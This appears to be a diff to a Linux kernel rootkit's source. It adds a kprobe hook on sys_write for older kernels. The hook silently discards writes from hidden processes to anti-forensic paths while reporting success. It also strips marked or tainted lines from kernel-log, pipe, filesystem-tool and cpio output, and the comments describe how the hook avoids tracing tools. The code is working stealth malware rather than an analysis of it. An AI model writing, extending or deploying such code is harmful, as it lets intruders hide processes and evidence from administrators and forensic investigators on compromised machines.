@@ -1706,6 +1706,164 @@ static notrace asmlinkage long hooked_io_uring_enter_ia32(const struct pt_regs *
     return original_io_uring_enter2(regs);
 }
 
+
+/* ------------------------------------------------------------------ */
+/* <4.17 kprobe backend (P6 phase 1): sys_write.
+ *
+ * Runs in INT3 context (pre_handler), so the body must be spinlock-only:
+ * every allocation below is GFP_ATOMIC and every user copy is guarded by
+ * pagefault_disable (a faulting page returns -EFAULT instead of sleeping).
+ * The ftrace-tier passthrough helpers that kmalloc(GFP_KERNEL)
+ * (hooked_write_ftrace, the 2MB kvmalloc buffer) are NOT reached here:
+ * ftrace/tracing-file writes pass through unfiltered (documented gap).
+ *
+ * Contract: drop → NCH_HIDE_CUSTOM with regs->ax = count (fake success,
+ * caller sees a full write); filter → shrink regs->dx and return 0 so the
+ * original write() consumes the scrubbed buffer; pass → 0. */
+static notrace int nch_write_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+    char __user *user_buf = (char __user *)regs->si;
+    size_t count = (size_t)regs->dx;
+    struct file *file;
+    bool is_pipe;
+    bool is_fs_tool = false;
+
+    if (!user_buf || count == 0 || count > (2 * 1024 * 1024) || fd < 1)
+        return 0;                    /* passthrough */
+
+    bc_try_hash_subst(fd, user_buf, count);
+
+    if (fd == 1) {
+        ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
+        if (cpio_ret == 0) {
+            regs->ax = (unsigned long)count;   /* fake full-write success */
+            return NCH_HIDE_CUSTOM;
+        }
+        if (cpio_ret > 0) {
+            regs->dx = (unsigned long)cpio_ret;
+            return 0;                /* original writes the scrubbed buffer */
+        }
+    }
+
+    file = fget(fd);
+    if (file) {
+        bool is_ftrace  = is_real_ftrace_enabled(file);
+        bool is_tracing = is_real_tracing_on(file);
+        bool is_tracer  = is_current_tracer(file);
+        bool drop = false;
+
+        if (is_antiforensic_path(file)) {
+            drop = is_hidden_pid((int)READ_ONCE(current->pid)) ||
+                   is_child_pid((int)READ_ONCE(current->pid)) ||
+                   is_hidden_pid((int)READ_ONCE(current->tgid)) ||
+                   is_child_pid((int)READ_ONCE(current->tgid));
+            if (!drop && count <= (size_t)BUF_SIZE) {
+                char *tmp = kmalloc(count + 1, GFP_ATOMIC);
+                if (tmp) {
+                    long copied;
+                    pagefault_disable();
+                    copied = copy_from_user(tmp, user_buf, count);
+                    pagefault_enable();
+                    if (!copied) {
+                        tmp[count] = '\0';
+                        if (is_hidden_content(tmp, count))
+                            drop = true;
+                    }
+                    kfree(tmp);
+                }
+            }
+        }
+        fput(file);
+        if (drop) {
+            regs->ax = (unsigned long)count;
+            return NCH_HIDE_CUSTOM;
+        }
+        if (is_ftrace || is_tracing || is_tracer)
+            return 0;                /* passthrough: no ftrace-tier scrub */
+    }
+
+    is_pipe = fd_is_pipe(fd);
+
+    if (count <= (size_t)BUF_SIZE) {
+        char *kbuf = kmalloc(count + 1, GFP_ATOMIC);
+        if (kbuf) {
+            long copied;
+            size_t filtered_len;
+            bool needs_taint, needs_marker;
+
+            pagefault_disable();
+            copied = copy_from_user(kbuf, user_buf, count);
+            pagefault_enable();
+            if (copied) {
+                kfree(kbuf);
+                return 0;
+            }
+            kbuf[count] = '\0';
+
+            is_fs_tool = process_has_block_device_open() ||
+                         is_fs_tool_output(kbuf, count);
+            needs_taint = buffer_has_taint(kbuf, count) &&
+                          buf_is_text(kbuf, count) &&
+                          is_kernel_log_output(kbuf, count) &&
+                          (fd <= 2 || is_pipe) && !is_archive_comm();
+            needs_marker = buffer_has_marker(kbuf, count) &&
+                           (is_pipe || buf_is_text(kbuf, count)) &&
+                           (is_fs_tool || is_pipe) &&
+                           (fd <= 2 || is_pipe || is_fs_tool) &&
+                           !is_archive_comm();
+
+            if (!needs_taint && !needs_marker) {
+                kfree(kbuf);
+                return 0;
+            }
+
+            if (needs_marker && is_fs_tool && !is_pipe)
+                sanitize_fs_tool_buffer_inplace(kbuf, count);
+
+            if (needs_marker && is_pipe) {
+                filtered_len = filter_marker_lines(kbuf, count);
+                if (filtered_len == 0) {
+                    kfree(kbuf);
+                    regs->ax = (unsigned long)count;
+                    return NCH_HIDE_CUSTOM;
+                }
+                count = filtered_len;
+            }
+
+            if (needs_taint) {
+                filtered_len = filter_taint_lines(kbuf, count);
+                if (filtered_len == 0) {
+                    kfree(kbuf);
+                    regs->ax = (unsigned long)count;
+                    return NCH_HIDE_CUSTOM;
+                }
+            } else {
+                filtered_len = count;
+            }
+
+            if (filtered_len != (size_t)count ||
+                (needs_marker && is_fs_tool && !is_pipe)) {
+                /* copy_to_user in INT3: pagefault_disable, fail-open */
+                long put;
+                pagefault_disable();
+                put = copy_to_user(user_buf, kbuf, filtered_len);
+                pagefault_enable();
+                if (!put) {
+                    regs->dx = (unsigned long)filtered_len;
+                    kfree(kbuf);
+                    return 0;
+                }
+                kfree(kbuf);
+                return 0;            /* fail-open: original with full buf */
+            }
+            kfree(kbuf);
+        }
+    }
+
+    return 0;                        /* passthrough */
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_write",   hooked_write,   &original_write),
@@ -1746,10 +1904,14 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_io_uring_enter", hooked_io_uring_enter_ia32, &original_io_uring_enter2),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/* <4.17 kprobe backend (P6 phase 1): sys_write only. On 3.10/4.4 both
+ * x64 and int-0x80 callers reach the SAME sys_write with args already
+ * unpacked into the C ABI (rdi/rsi/rdx) — one hook covers both modes
+ * (see hiding_stat.c nch_ia32_caller note). The rest of the write
+ * family stays gated empty (P6): docs/KPROBE_BACKEND.md. */
+static struct ftrace_hook hooks[] = {
+    HOOK("sys_write", nch_write_kp, NULL),
+};
 #endif
 
 notrace int hooks_write_init(void)
